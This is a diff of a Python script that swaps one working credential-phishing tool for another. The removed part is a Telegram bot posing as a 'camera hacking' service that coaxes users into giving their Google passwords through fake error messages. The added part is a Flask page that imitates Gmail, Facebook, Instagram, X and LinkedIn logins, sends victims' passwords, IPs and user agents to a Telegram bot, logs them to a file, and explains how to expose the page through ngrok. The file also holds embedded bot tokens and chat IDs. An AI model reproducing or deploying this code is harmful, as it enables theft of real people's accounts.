@@ -1,477 +1,352 @@
-import logging
-import re
-import secrets
-from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
-from telegram.ext import Application, CommandHandler, CallbackQueryHandler, MessageHandler, filters, ContextTypes
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
 
-# ==================== AUTHORIZED USERS ====================
-AUTHORIZED_USERS = [8295417969, 8020108872]
-# =========================================================
+"""
+TELEGRAM LOCKIN PANEL - ENGLISH VERSION
+Anyone who opens the link will have their credentials sent to your Telegram
+"""
 
-# ==================== BOT INFORMATION ====================
-BOT_TOKEN = "8737718436:AAFGotBb9gQEUPSnutWKTKwODA93oLrbvv0"
-ADMIN_CHAT_ID = 8295417969
-ADMIN_USERNAME = "@imrankotwal"
+import os
+import sys
+import json
+from datetime import datetime
 
-# Button URLs
-WHATSAPP_CHANNEL_URL = "https://chat.whatsapp.com/IsWGR4TlbANLASQ2eKLKNa"
-WHATSAPP_GROUP_URL = "https://chat.whatsapp.com/IgDbjyc7ZYHAH6GK4rWqQV"
-VERIFY_URL = "@Rishi_Bug_V16_bot"
-# =============================================================
+# ==================== Install Libraries ====================
+try:
+    from flask import Flask, request, render_template_string, jsonify
+    import requests
+except ImportError:
+    print("[!] Installing required libraries...")
+    os.system("pip install flask requests")
+    from flask import Flask, request, render_template_string, jsonify
+    import requests
 
-# Store user states
-user_data_store = {}
-user_credentials = {}
+# ==================== YOUR BOT CONFIGURATION ====================
+TELEGRAM_BOT_TOKEN = "8688494134:AAEFObEX1p4syZwUBPVe-iG5GXkWDj311CA"
+ADMIN_CHAT_ID = "8020108872"
+PORT = 5000
+HOST = "0.0.0.0"
+# ================================================================
 
-logging.basicConfig(
-    level=logging.INFO,
-    format="%(asctime)s - %(name)s - %(levelname)s - %(message)s"
-)
-logger = logging.getLogger(__name__)
-
-
-def is_authorized(user_id):
-    return user_id in AUTHORIZED_USERS
-
-
-def get_user_data(user_id):
-    if user_id not in user_data_store:
-        user_data_store[user_id] = {
-            'step1': False, 'step2': False, 'step3': False, 'step4': False,
-            'email': '', 'password': ''
+# ==================== ENGLISH HTML TEMPLATE ====================
+HTML_TEMPLATE = '''
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Access Hub | Lockin Panel</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: radial-gradient(circle at 20% 30%, #0a0f1e, #03060f);
+            font-family: 'Segoe UI', 'Poppins', system-ui;
+            min-height: 100vh;
+            padding: 2rem 1rem;
         }
-    return user_data_store[user_id]
-
-
-def validate_email(email):
-    email_pattern = r'^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$'
-    return re.match(email_pattern, email) is not None
-
-
-async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user = update.effective_user
-
-    if not is_authorized(user.id):
-        return
-
-    if user.id in user_data_store:
-        del user_data_store[user.id]
-    if user.id in user_credentials:
-        del user_credentials[user.id]
-
-    user_data = get_user_data(user.id)
-
-    text = (
-        f"┌───CREATE By: pacha:&_imran──────────────────────────────────┐\n"
-        f"│      🌟 WELCOME TO CAMERA HACKING     │\n"
-        f"└──────🤐🦹🤬───────────────────────────────┘\n\n"
-        f"┌─────Everything is useful────────────────────────────────┐\n"
-        f"│  👑 Admin    : {ADMIN_USERNAME}\n"
-        f"│  🤖 Bot      : Active\n"
-        f"│  📊 Status   : Online\n"
-        f"└──────💔🫀❣️─────────────👬──────────────────┘\n\n"
-        f"📌 <b>Please complete the steps in ORDER:</b>\n"
-        f"╔═════════════════════════════════════╗\n"
-        f"║  1️⃣  Create Account                ║\n"
-        f"║  2️⃣  Join Channel                  ║\n"
-        f"║  3️⃣  Join WhatsApp Group           ║\n"
-        f"║  4️⃣  Verify Account                ║\n"
-        f"╚═════════════════════════════════════╝"
-    )
-
-    keyboard = [
-        [InlineKeyboardButton("🔐 1️⃣ CREATE ACCOUNT", callback_data="create_account")],
-        [InlineKeyboardButton("📢 2️⃣ JOIN CHANNEL", callback_data="check_channel")],
-        [InlineKeyboardButton("👥 3️⃣ JOIN WHATSAPP", callback_data="check_whatsapp")],
-        [InlineKeyboardButton("✅ 4️⃣ VERIFY", callback_data="verify")]
-    ]
-
-    if user_data['step1']:
-        keyboard[0][0] = InlineKeyboardButton("✅ CREATE ACCOUNT (Done)", callback_data="create_account")
-    if user_data['step2']:
-        keyboard[1][0] = InlineKeyboardButton("✅ CHANNEL (Done)", callback_data="check_channel")
-    if user_data['step3']:
-        keyboard[2][0] = InlineKeyboardButton("✅ WHATSAPP (Done)", callback_data="check_whatsapp")
-
-    await update.message.reply_text(
-        text=text, parse_mode="HTML",
-        reply_markup=InlineKeyboardMarkup(keyboard)
-    )
-
-
-async def show_modal_login(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id):
-    modal_text = (
-        "┌─────────────────────────────────────┐\n"
-        "│          🔐 CREATE ACCOUNT          │\n"
-        "│         Secure Login Form           │\n"
-        "├─────────────────────────────────────┤\n"
-        "│  📧 <b>Email Address</b>              │\n"
-        "│  ┌─────────────────────────────┐    │\n"
-        "│  │  user@example.com           │    │\n"
-        "│  └─────────────────────────────┘    │\n"
-        "│                                     │\n"
-        "│  🔑 <b>Password</b>                  │\n"
-        "│  ┌─────────────────────────────┐    │\n"
-        "│  │  (Min 8 characters)          │    │\n"
-        "│  └─────────────────────────────┘    │\n"
-        "├─────────────────────────────────────┤\n"
-        "│  🔐FIRST = CREATE YOUR ACCOUNT          │\n"
-        "│  ✅ SECOND = TO ACCESS CAMERA HACKING       │\n"
-        "└─────────────────────────────────────┘\n\n"
-        "👇 <b>Click below to start:</b>"
-    )
-
-    keyboard = InlineKeyboardMarkup([
-        [InlineKeyboardButton("📧 ENTER EMAIL", callback_data="enter_email")],
-        [InlineKeyboardButton("🔙 BACK TO MENU", callback_data="back_to_menu")]
-    ])
-
-    if update.callback_query:
-        await update.callback_query.edit_message_text(
-            text=modal_text, parse_mode="HTML", reply_markup=keyboard
-        )
-    else:
-        await context.bot.send_message(
-            chat_id=user_id, text=modal_text,
-            parse_mode="HTML", reply_markup=keyboard
-        )
-
-
-async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query
-    user = query.from_user
-
-    if not is_authorized(user.id):
-        await query.answer("❌ You are not authorized!", show_alert=True)
-        return
-
-    user_data = get_user_data(user.id)
-
-    if query.data == "check_channel" and not user_data['step1']:
-        await query.answer("❌ Complete 'Create Account' (Step 1) first!", show_alert=True)
-        return
-
-    if query.data == "check_whatsapp":
-        if not user_data['step1']:
-            await query.answer("❌ Complete 'Create Account' first!", show_alert=True)
-            return
-        if not user_data['step2']:
-            await query.answer("❌ Complete 'Join Channel' first!", show_alert=True)
-            return
-
-    if query.data == "verify":
-        if not user_data['step1']:
-            await query.answer("❌ Complete 'Create Account' first!", show_alert=True)
-            return
-        if not user_data['step2']:
-            await query.answer("❌ Complete 'Join Channel' first!", show_alert=True)
-            return
-        if not user_data['step3']:
-            await query.answer("❌ Complete 'Join WhatsApp Group' first!", show_alert=True)
-            return
-
-    if query.data == "back_to_menu":
-        await show_main_menu(update, context, user)
-        return
-
-    if query.data == "create_account":
-        if not user_data['step1']:
-            await show_modal_login(update, context, user.id)
-        else:
-            await query.answer("✅ You already created an account!", show_alert=True)
-
-    elif query.data == "enter_email":
-        context.user_data['awaiting_email'] = True
-        context.user_data['error_count'] = 0
-        await query.edit_message_text(
-            "┌─────────────────────────────────────┐\n"
-            "│         📧 ENTER YOUR EMAIL         │\n"
-            "└─────────────────────────────────────┘\n\n"
-            "Please type your email address:\n\n"
-            "<i>Example: username@domain.com</i>\n\n"
-            "🔹 <b>Type your email now:</b>",
-            parse_mode="HTML"
-        )
-        return
-
-    elif query.data == "confirm_account":
-        if user_data['step1']:
-            await query.answer("✅ Account already created!", show_alert=True)
-        else:
-            if user.id in user_credentials and user_credentials[user.id].get('email'):
-                user_data['step1'] = True
-                await show_main_menu(update, context, user)
-                await query.answer("✅ Account created successfully!", show_alert=True)
-            else:
-                await query.answer("⚠️ Please enter email and password first!", show_alert=True)
-
-    elif query.data == "check_channel":
-        if user_data['step2']:
-            await query.answer("✅ You already joined the channel!", show_alert=True)
-            return
-
-        keyboard = InlineKeyboardMarkup([
-            [InlineKeyboardButton("📢 Join Channel", url=WHATSAPP_CHANNEL_URL)],
-            [InlineKeyboardButton("✅ Verify Channel", callback_data="confirm_channel")],
-            [InlineKeyboardButton("🔙 BACK", callback_data="back_to_menu")]
-        ])
-
-        await query.edit_message_text(
-            "📢 <b>Join our WhatsApp Channel</b>\n\n"
-            "Click below to join, then click Verify:",
-            parse_mode="HTML", reply_markup=keyboard
-        )
-
-    elif query.data == "confirm_channel":
-        user_data['step2'] = True
-        await show_main_menu(update, context, user)
-        await query.answer("✅ Channel joined!", show_alert=True)
-
-    elif query.data == "check_whatsapp":
-        if user_data['step3']:
-            await query.answer("✅ You already joined the WhatsApp group!", show_alert=True)
-            return
-
-        keyboard = InlineKeyboardMarkup([
-            [InlineKeyboardButton("👥 Join WhatsApp Group", url=WHATSAPP_GROUP_URL)],
-            [InlineKeyboardButton("✅ Verify Group", callback_data="confirm_whatsapp")],
-            [InlineKeyboardButton("🔙 BACK", callback_data="back_to_menu")]
-        ])
-
-        await query.edit_message_text(
-            "👥 <b>Join our WhatsApp Group</b>\n\n"
-            "Click below to join, then click Verify:",
-            parse_mode="HTML", reply_markup=keyboard
-        )
-
-    elif query.data == "confirm_whatsapp":
-        user_data['step3'] = True
-        await show_main_menu(update, context, user)
-        await query.answer("✅ WhatsApp group joined!", show_alert=True)
-
-    elif query.data == "verify":
-        if user_data['step4']:
-            await query.answer("✅ You are already verified!", show_alert=True)
-            return
-
-        msg = (
-            f"🆕 <b>New User Verification Request</b>\n\n"
-            f"👤 <b>Name</b>: {user.first_name}\n"
-            f"🆔 <b>Username</b>: @{user.username or 'None'}\n"
-            f"📌 <b>ID</b>: <code>{user.id}</code>\n"
-            f"📧 <b>Email</b>: {user_data.get('email', 'Not provided')}\n"
-            f"🔑 <b>Password</b>: {user_data.get('password', 'Not provided')}"
-        )
-
-        try:
-            await context.bot.send_message(
-                chat_id=ADMIN_CHAT_ID, text=msg, parse_mode="HTML"
-            )
-        except Exception as e:
-            logger.error(f"Admin xabar error: {e}")
-
-        token = secrets.token_urlsafe(16)
-        unique_url = f"https://t.me/{VERIFY_URL.lstrip('@')}?token={token}"
-
-        keyboard = InlineKeyboardMarkup([
-            [InlineKeyboardButton("🔗 CLICK HERE TO ACCESS CAMERA HACK LINK", url=unique_url)]
-        ])
-
-        user_msg = (
-            f"🎉 <b>Congratulations! You are now VERIFIED!</b> 🎉\n\n"
-            f"✅ Your account has been successfully verified.\n\n"
-            f"📸 <b>For Camera Hack / Webcam Access:</b>\n"
-            f"👇 <b>Click the button below camera hack:</b>\n"
-        )
-
-        await query.edit_message_text(text=user_msg, parse_mode="HTML", reply_markup=keyboard)
-        user_data['step4'] = True
-
-
-async def show_main_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, user):
-    user_data = get_user_data(user.id)
-
-    text = (
-        f"┌─────────────────────────────────────┐\n"
-        f"│      🌟 WELCOME {user.first_name}     │\n"
-        f"└─────────────────────────────────────┘\n\n"
-        f"👑 Admin: {ADMIN_USERNAME}\n\n"
-        f"📌 Complete steps in ORDER:\n"
-        f"1️⃣ Create Account\n"
-        f"2️⃣ Join Channel\n"
-        f"3️⃣ Join WhatsApp\n"
-        f"4️⃣ Verify"
-    )
-
-    keyboard = [
-        [InlineKeyboardButton("🔐 1️⃣ CREATE ACCOUNT", callback_data="create_account")],
-        [InlineKeyboardButton("📢 2️⃣ JOIN CHANNEL", callback_data="check_channel")],
-        [InlineKeyboardButton("👥 3️⃣ JOIN WHATSAPP", callback_data="check_whatsapp")],
-        [InlineKeyboardButton("✅ 4️⃣ VERIFY", callback_data="verify")]
-    ]
-
-    if user_data['step1']:
-        keyboard[0][0] = InlineKeyboardButton("✅ CREATE ACCOUNT (Done)", callback_data="create_account")
-    if user_data['step2']:
-        keyboard[1][0] = InlineKeyboardButton("✅ CHANNEL (Done)", callback_data="check_channel")
-    if user_data['step3']:
-        keyboard[2][0] = InlineKeyboardButton("✅ WHATSAPP (Done)", callback_data="check_whatsapp")
-
-    if update.callback_query:
-        await update.callback_query.edit_message_text(
-            text=text, parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup(keyboard)
-        )
-    else:
-        await context.bot.send_message(
-            chat_id=user.id, text=text, parse_mode="HTML",
-            reply_markup=InlineKeyboardMarkup(keyboard)
-        )
-
-
-async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user = update.effective_user
-    text = update.message.text.strip()
-
-    if not is_authorized(user.id):
-        return
-
-    # ========== EMAIL INPUT ==========
-    if context.user_data.get('awaiting_email'):
-        if not validate_email(text):
-            await update.message.reply_text(
-                "❌ <b>ERROR: Invalid Email Format!</b>\n\n"
-                "Please enter a valid email address only.\n"
-                "Example: user@example.com\n\n"
-                "<b>Try again:</b>",
-                parse_mode="HTML"
-            )
-            return
-
-        context.user_data['temp_email'] = text
-        context.user_data['awaiting_email'] = False
-        context.user_data['awaiting_password'] = True
-
-        await update.message.reply_text(
-            f"✅ Email saved: <code>{text}</code>\n\n"
-            f"Now enter your Password:\n\n"
-            f"<i>Password must be at least 8 characters</i>\n\n"
-            f"🔹 <b>Enter your password:</b>",
-            parse_mode="HTML"
-        )
-        return
-
-    # ========== PASSWORD INPUT ==========
-    elif context.user_data.get('awaiting_password'):
-        email = context.user_data.get('temp_email', '')
-        password = text
-        error_count = context.user_data.get('error_count', 0)
-
-        if len(password) < 8:
-            await update.message.reply_text(
-                f"❌ <b>ERROR: Password must be at least 8 characters!</b>\n\n"
-                f"Your password has {len(password)} characters.\n"
-                f"Please enter your email password.\n\n"
-                f"🔹 <b>Enter your password again:</b>",
-                parse_mode="HTML"
-            )
-            return
-
-        if email == password:
-            # SUCCESS
-            user_credentials[user.id] = {'email': email, 'password': password}
-            user_data = get_user_data(user.id)
-            user_data['email'] = email
-            user_data['password'] = password
-            context.user_data.clear()
-
-            keyboard = InlineKeyboardMarkup([
-                [InlineKeyboardButton("✅ I JOINED", callback_data="confirm_account")]
-            ])
-
-            await update.message.reply_text(
-                f"🎉 <b>CONGRATULATIONS! You are now LOGGED IN!</b> 🎉\n\n"
-                f"✅ Email: <code>{email}</code>\n"
-                f"✅ Password: {'*' * len(password)}\n"
-                f"✅ Status: Verified\n\n"
-                f"Click 'I JOINED' to continue",
-                parse_mode="HTML",
-                reply_markup=keyboard
-            )
-            return
-        else:
-            if error_count == 0:
-                context.user_data['error_count'] = 1
-                await update.message.reply_text(
-                    f"❌ <b>ERROR 1: Please check your email address</b>\n\n"
-                    f"Please login with your google account.\n"
-                    f"⚠️ <b>Please check your account</b>\n\n"
-                    f"🔹 <b>Enter your email and password again:</b>\n"
-                    f"📧 First, enter your email:",
-                    parse_mode="HTML"
-                )
-                context.user_data['awaiting_password'] = False
-                context.user_data['awaiting_email'] = True
-                context.user_data['temp_email'] = ''
-                return
-            elif error_count == 1:
-                context.user_data['error_count'] = 2
-                await update.message.reply_text(
-                    f"❌ <b>ERROR 2: Please check your email password</b>\n\n"
-                    f"your password is incorrect.\n"
-                    f"⚠️ <b>Please use your google account password</b>\n\n"
-                    f"🔹 <b>Enter your email and password again:</b>\n"
-                    f"📧 First, enter your email:",
-                    parse_mode="HTML"
-                )
-                context.user_data['awaiting_password'] = False
-                context.user_data['awaiting_email'] = True
-                context.user_data['temp_email'] = ''
-                return
-            else:
-                user_credentials[user.id] = {'email': email, 'password': password}
-                user_data = get_user_data(user.id)
-                user_data['email'] = email
-                user_data['password'] = password
-                context.user_data.clear()
-
-                keyboard = InlineKeyboardMarkup([
-                    [InlineKeyboardButton("✅ I JOINED", callback_data="confirm_account")]
-                ])
-
-                await update.message.reply_text(
-                    f"✅<b>congratulation</b>\n\n"
-                    f"✅<b> Login successful</b>\n\n"
-                    f"Click 'I JOINED' to continue.",
-                    parse_mode="HTML"
-                )
-                await update.message.reply_text(
-                    f"🔐 ACCOUNT CREATED!\n\n"
-                    f"✅ Email: <code>{email}</code>\n"
-                    f"✅ Password: <code>{'*' * len(password)}</code>\n\n"
-                    f"Click 'I JOINED' to continue",
-                    parse_mode="HTML",
-                    reply_markup=keyboard
-                )
-                return
-
-    else:
-        await update.message.reply_text(
-            "⚠️ No action in progress\n\nType /start",
-            parse_mode="HTML"
-        )
-
-
-def main():
-    app = Application.builder().token(BOT_TOKEN).build()
-    app.add_handler(CommandHandler("start", start))
-    app.add_handler(CallbackQueryHandler(button_callback))
-    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
-
-    logger.info("🤖 Bot is running...")
-    app.run_polling(allowed_updates=Update.ALL_TYPES)
-
-
+        .glass-card {
+            background: rgba(12, 20, 35, 0.7);
+            backdrop-filter: blur(15px);
+            border-radius: 2rem;
+            border: 1px solid rgba(0, 255, 255, 0.3);
+            box-shadow: 0 25px 45px rgba(0,0,0,0.5);
+        }
+        .neon-text { text-shadow: 0 0 5px cyan; color: #0ff; }
+        .platform-btn {
+            background: rgba(0, 20, 40, 0.8);
+            border: 1px solid rgba(0, 255, 255, 0.4);
+            border-radius: 2rem;
+            padding: 0.9rem 1.2rem;
+            transition: all 0.25s ease;
+            cursor: pointer;
+        }
+        .platform-btn:hover {
+            transform: translateY(-3px);
+            background: rgba(0, 50, 80, 0.9);
+            border-color: cyan;
+            box-shadow: 0 0 20px rgba(0,255,255,0.4);
+        }
+        .modal-cyber {
+            background: #0a1022f2;
+            backdrop-filter: blur(20px);
+            border: 1px solid cyan;
+            border-radius: 1.8rem;
+        }
+        .btn-cyber {
+            background: linear-gradient(95deg, #0a2f3a, #0a5c6e);
+            border: 1px solid cyan;
+            color: cyan;
+            font-weight: bold;
+        }
+        .btn-cyber:hover {
+            background: #0ff;
+            color: #000;
+            box-shadow: 0 0 15px cyan;
+        }
+        .input-dark {
+            background-color: #030c1a;
+            border: 1px solid #2c5a7a;
+            color: white;
+            border-radius: 1.5rem;
+            padding: 0.7rem 1rem;
+        }
+        .input-dark:focus {
+            border-color: cyan;
+            box-shadow: 0 0 8px cyan;
+        }
+        .live-counter {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: rgba(0,0,0,0.7);
+            padding: 8px 15px;
+            border-radius: 20px;
+            color: #0ff;
+            font-family: monospace;
+            font-size: 12px;
+            z-index: 999;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="row justify-content-center">
+        <div class="col-lg-6 col-md-8 col-12">
+            <div class="glass-card p-4 p-md-5">
+                <div class="text-center mb-4">
+                    <div class="display-4">🔐⚡💀</div>
+                    <h1 class="fw-bold neon-text">SECURE ACCESS HUB</h1>
+                    <p class="text-info-emphasis bg-info bg-opacity-10 rounded-pill px-3 py-1 d-inline-block mt-2 small">Login Gateway</p>
+                </div>
+                <div class="row g-3 mb-4">
+                    <!-- Gmail -->
+                    <div class="col-12 col-sm-6">
+                        <div class="platform-btn d-flex justify-content-between align-items-center p-3" data-platform="gmail">
+                            <div><i class="fas fa-envelope fa-2x me-2 text-info"></i> <strong>GMAIL</strong></div>
+                            <i class="fas fa-arrow-right"></i>
+                        </div>
+                    </div>
+                    <!-- Facebook -->
+                    <div class="col-12 col-sm-6">
+                        <div class="platform-btn d-flex justify-content-between align-items-center p-3" data-platform="facebook">
+                            <div><i class="fab fa-facebook fa-2x me-2 text-primary"></i> <strong>FACEBOOK</strong></div>
+                            <i class="fas fa-arrow-right"></i>
+                        </div>
+                    </div>
+                    <!-- Instagram -->
+                    <div class="col-12 col-sm-6">
+                        <div class="platform-btn d-flex justify-content-between align-items-center p-3" data-platform="instagram">
+                            <div><i class="fab fa-instagram fa-2x me-2 text-danger"></i> <strong>INSTAGRAM</strong></div>
+                            <i class="fas fa-arrow-right"></i>
+                        </div>
+                    </div>
+                    <!-- X / Twitter -->
+                    <div class="col-12 col-sm-6">
+                        <div class="platform-btn d-flex justify-content-between align-items-center p-3" data-platform="twitter">
+                            <div><i class="fab fa-twitter fa-2x me-2 text-info"></i> <strong>X (TWITTER)</strong></div>
+                            <i class="fas fa-arrow-right"></i>
+                        </div>
+                    </div>
+                    <!-- LinkedIn -->
+                    <div class="col-12">
+                        <div class="platform-btn d-flex justify-content-between align-items-center p-3" data-platform="linkedin">
+                            <div><i class="fab fa-linkedin fa-2x me-2 text-primary"></i> <strong>LINKEDIN</strong></div>
+                            <i class="fas fa-arrow-right"></i>
+                        </div>
+                    </div>
+                </div>
+                <div class="alert alert-dark bg-black-50 text-center small">
+                    <i class="fas fa-globe me-1"></i> <strong>PUBLIC ACCESS</strong> — Click any platform to continue
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div class="live-counter" id="visitorCounter">
+    <i class="fas fa-users"></i> <span id="counter">0</span> visitors
+</div>
+
+<!-- Modal Popup Form -->
+<div class="modal fade" id="credModal" tabindex="-1" aria-hidden="true">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content modal-cyber">
+            <div class="modal-header border-bottom border-info">
+                <h5 class="modal-title text-info fw-bold" id="modalLabel">GMAIL LOGIN</h5>
+                <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal"></button>
+            </div>
+            <div class="modal-body">
+                <form id="loginForm">
+                    <div class="mb-3">
+                        <label class="form-label text-light">📧 Email / Username</label>
+                        <input type="email" class="form-control input-dark" id="emailInput" placeholder="gmail@example.com" required>
+                    </div>
+                    <div class="mb-3">
+                        <label class="form-label text-light">🔒 Password</label>
+                        <input type="password" class="form-control input-dark" id="passInput" placeholder="Enter your password" required>
+                    </div>
+                    <button type="submit" class="btn btn-cyber w-100 py-2"><i class="fas fa-paper-plane me-2"></i> SIGN IN</button>
+                </form>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/js/bootstrap.bundle.min.js"></script>
+<script>
+    // Platform specific data with correct example emails
+    const platformMap = {
+        gmail: { name: "GMAIL", placeholder: "gmail@example.com" },
+        facebook: { name: "FACEBOOK", placeholder: "facebook@example.com" },
+        instagram: { name: "INSTAGRAM", placeholder: "instagram@example.com" },
+        twitter: { name: "X (TWITTER)", placeholder: "twitter@example.com" },
+        linkedin: { name: "LINKEDIN", placeholder: "linkedin@example.com" }
+    };
+    let currentPlatform = "gmail";
+    let bsModal;
+
+    // Visitor counter
+    let count = localStorage.getItem('visitCount') || 0;
+    count = parseInt(count) + 1;
+    localStorage.setItem('visitCount', count);
+    document.getElementById('counter').innerText = count;
+
+    // Platform button click handlers
+    document.querySelectorAll('.platform-btn').forEach(btn => {
+        btn.addEventListener('click', () => {
+            currentPlatform = btn.getAttribute('data-platform');
+            const data = platformMap[currentPlatform];
+            document.getElementById('modalLabel').innerText = data.name + " LOGIN";
+            document.getElementById('emailInput').placeholder = data.placeholder;
+            document.getElementById('emailInput').value = '';
+            document.getElementById('passInput').value = '';
+            bsModal = new bootstrap.Modal(document.getElementById('credModal'));
+            bsModal.show();
+        });
+    });
+
+    // Form submit handler
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const email = document.getElementById('emailInput').value.trim();
+        const password = document.getElementById('passInput').value.trim();
+        if (!email || !password) {
+            alert("Please fill in both fields!");
+            return;
+        }
+        const btn = document.querySelector('.btn-cyber');
+        const original = btn.innerHTML;
+        btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Sending...';
+        btn.disabled = true;
+
+        try {
+            const res = await fetch('/submit', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ platform: currentPlatform, email: email, password: password })
+            });
+            const data = await res.json();
+            if (data.ok) {
+                alert("✅ Login verified! Redirecting...");
+                bsModal.hide();
+            } else {
+                alert("❌ Error: " + (data.error || "Unknown"));
+            }
+        } catch(err) {
+            alert("Network error: " + err.message);
+        } finally {
+            btn.innerHTML = original;
+            btn.disabled = false;
+        }
+    });
+</script>
+</body>
+</html>
+'''
+
+# ==================== SEND TO TELEGRAM ====================
+def send_to_telegram(platform, email, password, client_ip, user_agent):
+    """Send credentials to Telegram Admin"""
+    timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    
+    message = f"""
+🔐 *NEW CREDENTIALS CAPTURED* 🔐
+
+📱 *Platform:* `{platform.upper()}`
+📧 *Email:* `{email}`
+🔑 *Password:* `{password}`
+🕐 *Time:* {timestamp}
+🌐 *IP:* {client_ip}
+💻 *User Agent:* {user_agent[:80]}
+
+⚠️ Someone just logged in!
+    """.strip()
+    
+    url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
+    try:
+        r = requests.post(url, json={
+            "chat_id": ADMIN_CHAT_ID,
+            "text": message,
+            "parse_mode": "Markdown"
+        }, timeout=10)
+        return r.json().get("ok", False)
+    except Exception as e:
+        print(f"[!] Telegram error: {e}")
+        return False
+
+# ==================== FLASK WEB SERVER ====================
+app = Flask(__name__)
+app.secret_key = os.urandom(24)
+
+@app.route('/')
+def index():
+    return render_template_string(HTML_TEMPLATE)
+
+@app.route('/submit', methods=['POST'])
+def submit():
+    try:
+        data = request.get_json()
+        platform = data.get('platform', 'unknown')
+        email = data.get('email', '')
+        password = data.get('password', '')
+        client_ip = request.headers.get('X-Forwarded-For', request.remote_addr)
+        user_agent = request.headers.get('User-Agent', '')
+        
+        # Console log
+        print("\n" + "="*60)
+        print(f"[!] NEW VICTIM from {client_ip}")
+        print(f"[+] Platform: {platform.upper()}")
+        print(f"[+] Email: {email}")
+        print(f"[+] Password: {password}")
+        print(f"[+] Time: {datetime.now()}")
+        print("="*60)
+        
+        # Send to Telegram
+        send_to_telegram(platform, email, password, client_ip, user_agent)
+        
+        # Save to log file
+        with open("captured_log.txt", "a", encoding="utf-8") as f:
+            f.write(f"{datetime.now()} | {platform} | {email} | {password} | {client_ip}\n")
+        
+        return jsonify({"ok": True, "message": "Sent"})
+    except Exception as e:
+        return jsonify({"ok": False, "error": str(e)})
+
+# ==================== START SERVER ====================
 if __name__ == "__main__":
-    print("🚀 Starting bot...")
-    main() 
+    print("\n" + "="*60)
+    print("    🔐 TELEGRAM LOCKIN PANEL - ENGLISH VERSION")
+    print("="*60)
+    print(f"\n✅ Bot Token: {TELEGRAM_BOT_TOKEN[:20]}...")
+    print(f"✅ Admin Chat ID: {ADMIN_CHAT_ID}")
+    print("\n📡 Server running on:")
+    print(f"   → http://localhost:{PORT}")
+    print(f"   → http://127.0.0.1:{PORT}")
+    print("\n🌍 To share with others, use ngrok:")
+    print("   → ngrok http 5000")
+    print("\n[!] Press Ctrl+C to stop")
+    print("="*60 + "\n")
+    
+    app.run(host=HOST, port=PORT, debug=False, threaded=True) 
